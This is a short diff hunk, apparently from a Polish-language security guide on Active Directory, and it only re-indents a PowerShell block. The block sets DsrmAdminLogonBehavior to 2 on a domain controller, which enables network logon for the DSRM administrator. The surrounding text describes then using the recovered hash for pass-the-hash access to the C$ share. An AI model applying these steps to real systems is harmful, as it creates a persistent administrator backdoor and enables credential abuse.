@@ -16,9 +16,9 @@ $lsaPath = 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa'
 $current = Get-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -ErrorAction SilentlyContinue
 
 if ($null -eq $current) {
-New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
+    New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
 } else {
-Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
+    Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
 }
 ```
 Odzyskany hash można następnie wykorzystać w sesji pass-the-hash, aby uzyskać dostęp do zasobów, takich jak administracyjny udział `C$`. W przypadku tego konta lokalnego użyj nazwy komputera kontrolera domeny jako wartości `/domain`:<sup>[[3]](#references)</sup>
